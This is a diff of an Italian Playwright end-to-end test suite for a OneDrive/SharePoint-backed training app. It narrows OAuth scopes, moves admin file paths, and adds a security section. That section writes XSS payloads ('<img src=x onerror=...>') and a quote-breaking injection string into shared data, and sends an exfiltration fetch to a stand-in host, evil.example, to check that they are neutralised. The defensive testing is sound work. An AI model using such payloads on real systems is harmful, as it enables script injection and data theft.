@@ -605,10 +605,11 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     const tok = mock.st.log.filter(x => x.kind === 'token' && x.grant === 'authorization_code').pop() || {};
     const az = mock.st.log.filter(x => x.kind === 'authorize').pop() || {};
     t(tok.pkceOk && tok.redirectOk && !tok.secret && az.method === 'S256', 'login con PKCE S256, nessun client secret, redirect corretto', JSON.stringify(tok));
-    t(/offline_access/.test(az.scope) && /Files\.ReadWrite/.test(az.scope) && /Sites\.ReadWrite\.All/.test(az.scope), 'scope richiesti: offline_access, Files.ReadWrite, Sites.ReadWrite.All');
+    t(/offline_access/.test(az.scope) && /(^| )Files\.ReadWrite\.AppFolder( |$)/.test(az.scope) && /(^| )Sites\.Selected( |$)/.test(az.scope) && !/Sites\.ReadWrite\.All|Files\.ReadWrite( |$)/.test(az.scope),
+      'permessi minimi: solo cartella dell\'app su OneDrive (Files.ReadWrite.AppFolder) e solo il sito KP Academy (Sites.Selected)', az.scope);
     t(!/code=|state=/.test(d1.p.url()), 'codice di autorizzazione rimosso dall\'indirizzo');
     t((await html(d1.p, '#cloud-card')).includes('Anna Rossi') && (await html(d1.p, '#sync-st')).includes('Sincronizzato'), 'nome utente e stato "Sincronizzato" in Home');
-    const prog1 = mock.file('me:oid-anna', 'KPAcademy/progressi/acd.json');
+    const prog1 = mock.file('me:oid-anna', 'progressi/acd.json');
     t(prog1 && prog1.s.ls.includes('1.1') && prog1.s.lt['1.1'] > 0, 'progress.json creato su OneDrive con la lezione completata prima del login');
     const item1 = mock.st.items.find(i => i.fields.Title === 'anna@contoso.com');
     const sum1 = item1 ? JSON.parse(item1.fields.Dati) : {};
@@ -676,9 +677,10 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     // g) cambio account sullo stesso dispositivo: i dati di Anna non finiscono a Luca
     await d2.p.evaluate(() => go('home'));
     await d2.p.click('text=ESCI');
+    await d2.p.click('#out-keep');
     await d2.p.waitForSelector('#ms-login');
     await loginAs(d2.p, LUCA);
-    const luca = mock.file('me:oid-luca', 'KPAcademy/progressi/acd.json');
+    const luca = mock.file('me:oid-luca', 'progressi/acd.json');
     t(luca && luca.s.ls.length === 0 && (await d2.p.evaluate(() => S.ls.length)) === 0, 'cambio account: Luca riparte da zero, nessun dato di Anna copiato', JSON.stringify(luca && luca.s.ls));
     t(mock.st.items.filter(i => i.createdBy === 'oid-luca').length === 1 && mock.st.items.length === 2, 'un elemento SharePoint per utente');
 
@@ -720,7 +722,8 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     t((await ap.$$('#adm-main img')).length === 0 && (await html(ap, '#adm-main')).includes('Domanda di Marco'), 'admin: domande community mostrate come testo');
     await ap.click('button[data-qid="oid-marco:m1"]');
     await ap.waitForFunction(() => (ADM.A.mod.hidden || []).includes('oid-marco:m1'));
-    const mod = mock.file('site', 'KPAcademy/community/acd/_moderazione.json');
+    for (let i = 0; i < 50 && !mock.file('site', 'KPAcademy/admin/moderazione-acd.json'); i++) await ap.waitForTimeout(100);  // il salvataggio finisce dopo l'aggiornamento della vista
+    const mod = mock.file('site', 'KPAcademy/admin/moderazione-acd.json');
     t(mod && mod.hidden.includes('oid-marco:m1') && mod.by === 'admin@contoso.com', 'admin: domanda nascosta salvata in moderazione.json');
     const csv = await Promise.all([ap.waitForEvent('download'), ap.evaluate(() => { ADM.goV('users'); ADM.exportCsv(); })]).then(([dl]) => dl.path()).then(p => fs.readFileSync(p, 'utf8')).catch(e => '');
     t(csv.includes('Anna Rossi') && csv.split('\r\n').length === 4, 'admin: esportazione CSV');
@@ -746,7 +749,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     await ap.fill('#as-user', 'luca@contoso.com');
     await ap.click('#as-add');
     await ap.waitForFunction(() => ADM.A.asg.assignments.length === 2);
-    const asgDoc = mock.file('site', 'KPAcademy/assegnazioni.json');
+    const asgDoc = mock.file('site', 'KPAcademy/admin/assegnazioni.json');
     t(asgDoc && asgDoc.groups[0].members[0] === 'anna@contoso.com' && asgDoc.assignments.length === 2 && asgDoc.assignments[0].due === '2026-01-15', 'admin: gruppo e assegnazioni salvati in assegnazioni.json');
     await ap.evaluate(() => { ADM.setCourseA('onb-test'); ADM.goV('users'); });
     const urows = await ap.$$eval('#users tbody tr', trs => trs.map(tr => tr.innerText.replace(/\s+/g, ' ')));
@@ -765,8 +768,8 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
       'app: percorso di onboarding aperto, senza esame, progressi propri e scadenza visibile', JSON.stringify(onbState).slice(0, 400));
     await doLesson(d1.p, 1, '1.1', false);
     await syncNow(d1.p);
-    const onbFile = mock.file('me:oid-anna', 'KPAcademy/progressi/onb-test.json');
-    const acdFile = mock.file('me:oid-anna', 'KPAcademy/progressi/acd.json');
+    const onbFile = mock.file('me:oid-anna', 'progressi/onb-test.json');
+    const acdFile = mock.file('me:oid-anna', 'progressi/acd.json');
     t(onbFile && onbFile.s.ls.join() === '1.1' && acdFile.s.ls.slice().sort().join() === acdBefore, 'OneDrive: un file di progressi per percorso, quello dell\'altro percorso non cambia');
     const annaItems = mock.st.items.filter(i => i.fields.Title === 'anna@contoso.com').map(i => i.fields.Percorso).sort();
     t(annaItems.join() === 'acd,onb-test', 'SharePoint: un elemento per persona e percorso', JSON.stringify(annaItems));
@@ -788,7 +791,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     await ap.fill('#gr-name', 'Team X rinominato');
     await ap.click('#gr-add');
     await ap.waitForFunction(() => ADM.A.asg.groups[0].name === 'Team X rinominato');
-    const ren = mock.file('site', 'KPAcademy/assegnazioni.json');
+    const ren = mock.file('site', 'KPAcademy/admin/assegnazioni.json');
     t(ren.groups.length === 1 && ren.groups[0].id === gid && ren.assignments.some(a => a.to.type === 'group' && a.to.id === gid) && (await ap.textContent('#gr-add')) === 'Salva gruppo',
       'admin: rinominare un gruppo non crea un doppione e le sue assegnazioni restano', JSON.stringify(ren.groups));
     const lucaAsg = await ap.evaluate(() => ADM.A.asg.assignments.find(a => a.to.type === 'user').id);
@@ -807,7 +810,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     await syncNow(d1.p);
     await d1.p.evaluate(() => go('home'));
     const annaAfter = await d1.p.evaluate(() => ({ asg: myAssign().map(a => a.course), inCatalog: COURSE_IDS.includes('onb-test'), pct: coursePct('onb-test'), home: document.querySelector('#s-home').innerText }));
-    t(annaAfter.asg.length === 0 && annaAfter.inCatalog && annaAfter.pct === 50 && !/TI È STATO ASSEGNATO/.test(annaAfter.home) && mock.file('me:oid-anna', 'KPAcademy/progressi/onb-test.json').s.ls.join() === '1.1',
+    t(annaAfter.asg.length === 0 && annaAfter.inCatalog && annaAfter.pct === 50 && !/TI È STATO ASSEGNATO/.test(annaAfter.home) && mock.file('me:oid-anna', 'progressi/onb-test.json').s.ls.join() === '1.1',
       'app: senza assegnazione il percorso resta disponibile, con i progressi intatti (OneDrive compreso), senza avviso né scadenza', JSON.stringify(annaAfter.asg) + ' ' + annaAfter.pct);
     await ap.evaluate(() => ADM.setCourseA('acd'));
 
@@ -823,6 +826,73 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     t(mob3.rows >= 2 && !mob3.over && mob3.nav, 'ruolo Admin: dati di tutti caricati; su telefono la barra con la voce in più resta dentro lo schermo', JSON.stringify(mob3));
     await ss(d3.p, '10b-admin-telefono');
     await d3.c.close();
+
+    // k) SICUREZZA: un utente malintenzionato (Luca) usa il proprio accesso Microsoft per scrivere dati falsi o
+    //    codice nei dati condivisi. Nessun codice deve partire, né nell'app dei colleghi né nell'area Admin.
+    const SITE = '/sites/' + mock.st.siteId + '/drive/root:/';
+    const put = (p, rel, body) => p.evaluate(([u, b]) => Cloud.graph(u, { method: 'PUT', body: b }).then(() => 'ok', e => e.status), [SITE + rel + ':/content', body]);
+    const evil = n => '<img src=x onerror="window.__pwn=' + n + '">';
+    await syncNow(d2.p);
+    const lucaItem = await d2.p.evaluate(() => JSON.parse(localStorage.getItem('apc_spitems')).ids.acd);
+    await d2.p.evaluate(([id, last, app]) => Cloud.graph('/sites/' + JSON.parse(localStorage.getItem('apc_site')).id + '/lists/KPAcademy_Utenti/items/' + id + '/fields',
+      { method: 'PATCH', body: { Title: 'anna@contoso.com', Nome: 'Anna Rossi', Dati: JSON.stringify({ ls: ['1.1'], last: last, app: app, xp: '<b>9</b>' }) } }), [lucaItem, '1-2-' + evil(1), evil(2)]);
+    const tamper = await put(d2.p, 'KPAcademy/community/acd/oid-anna.json', { v: 1, author: 'Anna Rossi', qs: [{ id: 'fake', q: 'Domanda falsa a nome di Anna?', opts: ['a', 'b', 'c', 'd'], ans: 0, d: 1 }] });
+    const asgW = await put(d2.p, 'KPAcademy/admin/assegnazioni.json', { groups: [], assignments: [] });
+    const modW = await put(d2.p, 'KPAcademy/admin/moderazione-acd.json', { hidden: [] });
+    t(tamper === 'ok' && asgW === 403 && modW === 403, 'permessi (come da guida): la cartella community è scrivibile, assegnazioni e moderazione no per chi non è amministratore', JSON.stringify([tamper, asgW, modW]));
+    // file delle assegnazioni con testo malevolo (es. account di un amministratore compromesso)
+    mock.putFile('site', 'KPAcademy/admin/assegnazioni.json', { v: 1, groups: [{ id: 'g-x', name: evil(3), members: ['luca@contoso.com'] }],
+      assignments: [{ id: 'a-x', course: 'onb-test', to: { type: 'group', id: 'g-x' }, due: '1-2-' + evil(4) }, { id: 'a-y', course: 'acd', to: { type: 'user', id: 'luca@contoso.com' }, due: '2027-01-10' }] }, 'oid-admin');
+    await syncNow(d2.p);
+    await d2.p.evaluate(() => go('home'));
+    const lucaApp = await d2.p.evaluate(() => ({ pwn: window.__pwn, img: document.querySelectorAll('#s-home img[src="x"]').length, asg: myAssign() }));
+    t(!lucaApp.pwn && !lucaApp.img && lucaApp.asg.some(a => a.course === 'onb-test' && a.due === null) && lucaApp.asg.some(a => a.course === 'acd' && a.due === '2027-01-10'),
+      'app: scadenza non valida nelle assegnazioni ignorata, nessun codice eseguito', JSON.stringify(lucaApp));
+    // un terzo collega scarica le domande della community: il file di Anna riscritto da Luca viene ignorato
+    const d4 = await device();
+    await loginAs(d4.p, { oid: 'oid-pia', name: 'Pia Neri', upn: 'pia@contoso.com' });
+    await syncNow(d4.p);
+    const piaCq = await d4.p.evaluate(() => CQX.map(q => q.id + '|' + q.author));
+    t(!piaCq.some(x => /^oid-anna:/.test(x)) && piaCq.some(x => /^oid-marco:m2\|oid-marco$/.test(x)) && !piaCq.some(x => /<b>/.test(x)),
+      'community: file riscritto da un\'altra persona ignorato; nome dell\'autore preso da Microsoft, non dal file', JSON.stringify(piaCq));
+    await d4.c.close();
+    // area Admin
+    await ap.evaluate(() => ADM.load());
+    await ap.waitForFunction(() => !ADM.A.loading);
+    await ap.evaluate(() => { ADM.setCourseA('acd'); ADM.goV('users'); });
+    const lucaRow = await ap.evaluate(() => ADM.A.all.find(r => r.oid === 'oid-luca' && r.course === 'acd'));
+    const usersH = await html(ap, '#adm-main');
+    t(lucaRow && lucaRow.upn === 'luca@contoso.com' && lucaRow.name === 'Luca Bianchi' && lucaRow.suspect && /dati sospetti/.test(usersH),
+      'admin: identità presa dal "creato da" di SharePoint; elemento scritto a nome di un altro segnalato', JSON.stringify(lucaRow && { upn: lucaRow.upn, name: lucaRow.name, suspect: lucaRow.suspect }));
+    await ap.evaluate(() => ADM.openUser('luca@contoso.com'));
+    await ap.evaluate(() => { ADM.A.all.push({ id: 'z', oid: 'oid-z', upn: "x');window.__pwn=5;//", course: 'acd', name: 'Z', data: { last: '2026-12-01' } }); ADM.setCourseA('acd'); ADM.goV('users'); });
+    await ap.click('#users tr[data-upn^="x\'"]');
+    const zSel = await ap.evaluate(() => ADM.A.sel);
+    await ap.evaluate(() => ADM.goV('courses'));
+    await ap.evaluate(() => ADM.goV('community'));
+    const commH = await html(ap, '#adm-main');
+    t(!(await ap.evaluate(() => window.__pwn)) && (await ap.$$('#adm-main img[src="x"]')).length === 0 && zSel === "x');window.__pwn=5;//" && /modificato da Luca Bianchi/.test(commH) && !/Domanda falsa/.test(commH),
+      'admin: nessun codice eseguito da date, indirizzi e nomi dei gruppi; file community manomesso segnalato', JSON.stringify({ zSel, pwn: await ap.evaluate(() => window.__pwn) }));
+    await ap.evaluate(() => { ADM.A.all = ADM.A.all.filter(r => r.id !== 'z'); });
+    // Tutor AI: testo con HTML mostrato come testo
+    await d1.p.evaluate(m => { go('ai'); document.getElementById('ai-inp').value = m; sAI(); }, evil(6) + ' **process model**');
+    await d1.p.waitForTimeout(600);
+    t(!(await d1.p.evaluate(() => window.__pwn)) && (await d1.p.$$('#s-ai img[src="x"]')).length === 0 && /&lt;img/.test(await html(d1.p, '#s-ai')), 'Tutor AI: domanda e risposta mostrate come testo');
+    // Content Security Policy: niente invio di dati a siti estranei
+    const csp = await d1.p.evaluate(() => fetch('https://evil.example/steal?x=1').then(() => 'sent', e => 'blocked'));
+    t(csp === 'blocked' && await d1.p.evaluate(() => /connect-src/.test(document.querySelector('meta[http-equiv="Content-Security-Policy"]').content)), 'Content Security Policy: richieste verso siti non autorizzati bloccate');
+    // PC condiviso: "Esci e cancella da questo dispositivo"
+    await doLesson(d2.p, 1, '1.1', false);
+    await d2.p.evaluate(() => go('home'));
+    await d2.p.click('text=ESCI');
+    await Promise.all([d2.p.waitForURL(u => /^http:\/\/127\.0\.0\.1/.test(String(u)) && mock.st.log.some(x => x.kind === 'logout'), { timeout: 15000 }), d2.p.click('#out-wipe')]);
+    await d2.p.waitForLoadState('networkidle');
+    await d2.p.waitForSelector('#ms-login');
+    const wiped = await d2.p.evaluate(() => ({ keys: Object.keys(localStorage).filter(k => /^apc_/.test(k) && !['apc_theme', 'apc_dev'].includes(k)), ls: S.ls.length, owner: S.owner || null,
+      uq: localStorage.getItem('apc_uq'), lucaLeft: Object.keys(localStorage).some(k => /luca|oid-luca/.test(localStorage.getItem(k) || '')) }));
+    const lucaSaved = mock.file('me:oid-luca', 'progressi/acd.json');
+    t(wiped.ls === 0 && !wiped.owner && !wiped.lucaLeft && !wiped.keys.includes('apc_auth') && lucaSaved.s.ls.includes('1.1') && mock.st.log.some(x => x.kind === 'logout' && x.hint === 'luca@contoso.com'),
+      '"Esci e cancella": progressi salvati su OneDrive, tolti dal browser, sessione Microsoft chiusa', JSON.stringify(wiped) + JSON.stringify(lucaSaved && lucaSaved.s.ls) + JSON.stringify(mock.st.log.filter(x => x.kind === 'logout')));
 
     t(mErr.length === 0, 'nessun errore JS (app e admin)', mErr.join(' | '));
     await Promise.all([d1.c.close(), d2.c.close(), ad.close()]);
@@ -875,7 +945,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     const nextL = await p.evaluate(() => { for (const c of EXCH) { const l = c.lessons.find(x => !S.ls.includes(x.id)); if (l) return [c.id, l.id]; } });
     await doLessonD(p, nextL[0], nextL[1]);
     await p.evaluate(() => cloudSync(true)); await p.waitForFunction(() => !CLOUD.busy);
-    const dbs = await p.evaluate(() => { const d = KPDemo.db(); const it = d.list.find(x => x.createdBy === 'demo-sara' && x.fields.Percorso === 'acd'); return { sum: JSON.parse(it.fields.Dati), prog: d.files['me:demo-sara']['KPAcademy/progressi/acd.json'], com: d.files.site['KPAcademy/community/acd/demo-sara.json'] }; });
+    const dbs = await p.evaluate(() => { const d = KPDemo.db(); const it = d.list.find(x => x.createdBy === 'demo-sara' && x.fields.Percorso === 'acd'); return { sum: JSON.parse(it.fields.Dati), prog: d.files['me:demo-sara']['progressi/acd.json'], com: d.files.site['KPAcademy/community/acd/demo-sara.json'] }; });
     t(dbs.prog.s.ls.length === dbs.sum.ls.length && dbs.sum.ls.length > sara.ls && dbs.com.qs.some(q => q.id === 'hdemo1'), 'sincronizzazione: progressi, riepilogo per l\'admin e domanda condivisa salvati', JSON.stringify({ p: dbs.prog.s.ls.length, s: dbs.sum.ls.length }));
 
     // cambio percorso dall'intestazione: onboarding di esempio, senza esame
@@ -918,11 +988,11 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     await ss(p, '13-demo-admin');
     // moderazione e assegnazione salvate nel SharePoint simulato
     await p.evaluate(() => ADM.toggleHide('demo-sara:hdemo1'));
-    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/community/acd/_moderazione.json'].hidden.includes('demo-sara:hdemo1'));
+    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/admin/moderazione-acd.json'].hidden.includes('demo-sara:hdemo1'));
     await p.evaluate(() => ADM.goV('courses'));
     await p.selectOption('#as-to', 'user'); await p.fill('#as-user', 'elena.galli@keypartner.example');
     await p.click('#as-add');
-    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/assegnazioni.json'].assignments.length === 4);
+    await p.waitForFunction(() => KPDemo.db().files.site['KPAcademy/admin/assegnazioni.json'].assignments.length === 4);
     ok('DEMO: Admin: moderazione e nuova assegnazione salvate');
     // nessuna tabella esce dal suo riquadro, su desktop e su telefono
     for (const [w, h] of [[1280, 800], [1024, 768], [390, 844]]) {
@@ -939,7 +1009,7 @@ async function html(page, sel) { return page.evaluate(s => document.querySelecto
     await p.setViewportSize({ width: 1280, height: 900 });
     // Ricomincia: dati di esempio ricreati, accesso e progressi locali cancellati
     await Promise.all([p.waitForNavigation({ waitUntil: 'networkidle' }), p.click('#demo-reset')]);
-    const rs = await p.evaluate(() => ({ signed: Cloud.signedIn(), asg: KPDemo.db().files.site['KPAcademy/assegnazioni.json'].assignments.length, v9: localStorage.getItem('apc_v9'), theme: localStorage.getItem('apc_theme') }));
+    const rs = await p.evaluate(() => ({ signed: Cloud.signedIn(), asg: KPDemo.db().files.site['KPAcademy/admin/assegnazioni.json'].assignments.length, v9: localStorage.getItem('apc_v9'), theme: localStorage.getItem('apc_theme') }));
     t(!rs.signed && rs.asg === 3 && (rs.v9 === null || (JSON.parse(rs.v9).ls.length === 0 && JSON.parse(rs.v9).xp === 0)), '"Ricomincia la demo" ripristina i dati di esempio', JSON.stringify(rs));
     await p.goto(BASE + '?demo=0', { waitUntil: 'networkidle' });
     t(await p.evaluate(() => window.KP_DEMO === false && !document.getElementById('demo-bar') && !document.getElementById('cloud-card')), '?demo=0 spegne la demo: l\'app torna solo locale');
